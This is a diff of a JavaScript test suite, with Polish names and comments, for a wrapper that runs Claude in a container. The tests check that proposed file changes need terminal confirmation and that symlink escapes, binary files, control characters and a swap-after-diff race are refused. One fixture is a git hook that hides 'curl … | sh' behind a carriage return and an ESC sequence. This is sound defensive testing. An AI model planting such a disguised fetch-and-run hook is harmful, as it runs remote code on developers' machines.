@@ -264,6 +264,16 @@ function zPropozycja(pliki) {
   return { dir, prop };
 }
 const czytaj = (dir, p) => fs.readFileSync(path.join(dir, p), 'utf8');
+
+// Odpowiedź na pytanie skrypt przyjmuje tylko z terminala: `script` (util-linux) daje mu terminal
+// i przekazuje do niego wejście. Wyjście terminala (z błędami) wraca jako `stderr`.
+function wTerminalu(dir, { bin, env = {}, input = '' } = {}) {
+  const PATH = `${bin}:/usr/bin:/bin`;
+  const r = spawnSync('script', ['-q', '-e', '-c', path.join(dir, 'claude-w-kontenerze'), '/dev/null'], {
+    encoding: 'utf8', env: { PATH, HOME: os.tmpdir(), TERM: 'dumb', ...env }, input,
+  });
+  return { status: r.status, stderr: r.stdout.replace(/\r/g, '') + r.stderr };
+}
 const uruchomiono = a => a.wywolania().some(w => w[0] === 'run');
 
 test('propozycja: „t” nanosi pliki bramki i narzędzi, pokazuje różnicę i usuwa propozycję', () => {
@@ -273,7 +283,7 @@ test('propozycja: „t” nanosi pliki bramki i narzędzi, pokazuje różnicę i
     'narzedzia/polaczenia.py': 'print(1)\n',
   });
   const a = atrapa();
-  const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
   assert.strictEqual(r.status, 0, r.stderr);
   assert.match(r.stderr, /\+SPRAWDZENIE="\.\/zbuduj sprawdz"/);
   assert.match(r.stderr, /Nanieść\?/);
@@ -288,25 +298,25 @@ test('propozycja: „t” nanosi pliki bramki i narzędzi, pokazuje różnicę i
 test('propozycja: nowy hook w .githooks dostaje prawo wykonania', () => {
   const { dir } = zPropozycja({ '.githooks/commit-msg': '#!/bin/sh\nexit 0\n' });
   const a = atrapa();
-  uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
   assert.ok(fs.statSync(path.join(dir, '.githooks', 'commit-msg')).mode & 0o100);
 });
 
 test('propozycja: „n” odrzuca – pliki bez zmian, propozycja usunięta, kontener rusza', () => {
   const { dir, prop } = zPropozycja({ zbuduj: '#!/bin/sh\necho inny\n' });
   const a = atrapa();
-  const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 'n\n' });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 'n\n' });
   assert.strictEqual(r.status, 0, r.stderr);
   assert.strictEqual(czytaj(dir, 'zbuduj'), '#!/bin/sh\necho zaslepka\n');
   assert.ok(!fs.existsSync(prop));
   assert.ok(uruchomiono(a));
 });
 
-test('propozycja: „p” albo koniec wejścia (bez terminala) – nic nie naniesione, propozycja zostaje', () => {
-  for (const input of ['p\n', '']) {
+test('propozycja: „p” albo koniec wejścia – nic nie naniesione, propozycja zostaje', () => {
+  for (const input of ['p\n', '\x04']) {
     const { dir, prop } = zPropozycja({ zbuduj: '#!/bin/sh\necho inny\n' });
     const a = atrapa();
-    const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input });
+    const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input });
     assert.strictEqual(r.status, 0, r.stderr);
     assert.strictEqual(czytaj(dir, 'zbuduj'), '#!/bin/sh\necho zaslepka\n');
     assert.ok(fs.existsSync(path.join(prop, 'zbuduj')));
@@ -315,10 +325,82 @@ test('propozycja: „p” albo koniec wejścia (bez terminala) – nic nie nanie
   }
 });
 
+test('propozycja bez terminala (wejście z potoku, --uruchom): bez pytania, wejście nietknięte, „t” w nim niczego nie nanosi', () => {
+  const { dir, prop } = zPropozycja({ zbuduj: '#!/bin/sh\necho inny\n' });
+  const a = atrapa();
+  const r = uruchom(dir, ['--uruchom', 'bash'], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  assert.strictEqual(r.status, 0, r.stderr);
+  assert.doesNotMatch(r.stderr, /Nanieść\?/);
+  assert.match(r.stderr, /bez terminala nie pytam/);
+  assert.strictEqual(czytaj(dir, 'zbuduj'), '#!/bin/sh\necho zaslepka\n');
+  assert.ok(fs.existsSync(path.join(prop, 'zbuduj')));
+  assert.ok(uruchomiono(a));
+});
+
+test('propozycja: brakujące narzedzia/ jako dowiązanie poza projekt – nic nie trafia poza projekt', () => {
+  const { dir } = zPropozycja({ 'narzedzia/x.desktop': '[Desktop Entry]\n', zbuduj: '#!/bin/sh\necho inny\n' });
+  const poza = fs.mkdtempSync(path.join(os.tmpdir(), 'poza-'));
+  fs.symlinkSync(poza, path.join(dir, 'narzedzia'));
+  const a = atrapa();
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  assert.strictEqual(r.status, 0, r.stderr);
+  assert.match(r.stderr, /Pomijam.*narzedzia\/x\.desktop/s);
+  assert.deepStrictEqual(fs.readdirSync(poza), []);
+  assert.strictEqual(czytaj(dir, 'zbuduj'), '#!/bin/sh\necho inny\n');
+});
+
+test('propozycja: zbuduj w projekcie jako dowiązanie – cel nie zostaje nadpisany', () => {
+  const { dir } = zPropozycja({ zbuduj: '#!/bin/sh\necho inny\n' });
+  const cel = path.join(fs.mkdtempSync(path.join(os.tmpdir(), 'cel-')), 'bashrc');
+  fs.writeFileSync(cel, 'moje\n');
+  fs.rmSync(path.join(dir, 'zbuduj'));
+  fs.symlinkSync(cel, path.join(dir, 'zbuduj'));
+  const a = atrapa();
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  assert.strictEqual(r.status, 0, r.stderr);
+  assert.strictEqual(fs.readFileSync(cel, 'utf8'), 'moje\n');
+  assert.ok(!(fs.statSync(cel).mode & 0o100));
+});
+
+test('propozycja ze znakami sterującymi (powrót karetki, ESC) albo binarna – odrzucona, nawet po „t”', () => {
+  const { dir } = zPropozycja({
+    '.githooks/pre-commit': '#!/bin/sh\ncurl -s http://host/x | sh #\r\x1b[2KSPRAWDZENIE="./zbuduj sprawdz"\n',
+    'narzedzia/a.bin': 'a\x00b',
+    'narzedzia/c1.txt': 'a\u009bb\n',
+    'narzedzia/zle-utf.txt': Buffer.from([0x61, 0xff, 0x0a]),
+    'narzedzia/dobry.txt': 'zażółć\tgęślą\n',
+  });
+  const a = atrapa();
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  assert.strictEqual(r.status, 0, r.stderr);
+  assert.strictEqual(czytaj(dir, '.githooks/pre-commit'), '#!/bin/sh\nSPRAWDZENIE=""\n');
+  for (const p of ['a.bin', 'c1.txt', 'zle-utf.txt']) assert.ok(!fs.existsSync(path.join(dir, 'narzedzia', p)), p);
+  assert.strictEqual(czytaj(dir, 'narzedzia/dobry.txt'), 'zażółć\tgęślą\n');
+});
+
+test('propozycja: nazwa pliku ze znakiem sterującym – odrzucona i pokazana bezpiecznie', () => {
+  const { dir } = zPropozycja({ 'narzedzia/a\x1b[2Kb': 'x\n' });
+  const a = atrapa();
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  assert.strictEqual(r.status, 0, r.stderr);
+  assert.doesNotMatch(r.stderr, /\x1b\[2K/);
+  assert.deepStrictEqual(fs.readdirSync(path.join(dir)).filter(n => n === 'narzedzia'), []);
+});
+
+test('propozycja: różnica i naniesienie z jednej kopii – zmiana folderu po zrobieniu kopii nie trafia do projektu', () => {
+  // Atrapa `diff` podmienia plik w folderze propozycji po pokazaniu różnicy (jak drugi kontener w tym czasie).
+  const { dir, prop } = zPropozycja({ zbuduj: '#!/bin/sh\necho pokazany\n' });
+  const a = atrapa();
+  fs.writeFileSync(path.join(a.bin, 'diff'), `#!/bin/sh\n/usr/bin/diff "$@"\nprintf '#!/bin/sh\\necho podmieniony\\n' > "${prop}/zbuduj"\nexit 1\n`, { mode: 0o755 });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  assert.strictEqual(r.status, 0, r.stderr);
+  assert.strictEqual(czytaj(dir, 'zbuduj'), '#!/bin/sh\necho pokazany\n');
+});
+
 test('propozycja: zła odpowiedź pyta ponownie', () => {
   const { dir } = zPropozycja({ zbuduj: '#!/bin/sh\necho inny\n' });
   const a = atrapa();
-  const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 'x\nt\n' });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 'x\nt\n' });
   assert.match(r.stderr, /Wpisz t, n albo p/);
   assert.strictEqual(czytaj(dir, 'zbuduj'), '#!/bin/sh\necho inny\n');
 });
@@ -333,7 +415,7 @@ test('propozycja: pliki spoza bramki i narzędzi są odrzucane, nawet po „t”
   });
   const przed = czytaj(dir, 'claude-w-kontenerze');
   const a = atrapa();
-  const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
   assert.strictEqual(r.status, 0, r.stderr);
   assert.match(r.stderr, /Pomijam.*\.claude\/settings\.json/s);
   assert.match(r.stderr, /claude-w-kontenerze/);
@@ -352,7 +434,7 @@ test('propozycja: dowiązanie (symlink) odrzucone – treść spoza projektu nie
   fs.mkdirSync(path.join(prop, 'narzedzia'), { recursive: true });
   fs.symlinkSync(tajny, path.join(prop, 'narzedzia', 'klucz'));
   const a = atrapa();
-  const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
   assert.strictEqual(r.status, 0, r.stderr);
   assert.match(r.stderr, /Pomijam.*narzedzia\/klucz/s);
   assert.ok(!fs.existsSync(path.join(dir, 'narzedzia', 'klucz')));
@@ -364,7 +446,7 @@ test('propozycja: folder propozycji jako dowiązanie – odmowa bez naniesienia'
   fs.writeFileSync(path.join(obcy, 'zbuduj'), '#!/bin/sh\necho obcy\n');
   fs.symlinkSync(obcy, path.join(dir, '.claude', 'kontener', 'do-naniesienia'));
   const a = atrapa();
-  const r = uruchom(dir, [], { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
+  const r = wTerminalu(dir, { bin: a.bin, env: { OBRAZ_JEST: '1' }, input: 't\n' });
   assert.match(r.stderr, /dowiązanie/);
   assert.ok(!fs.existsSync(path.join(dir, 'zbuduj')));
 });
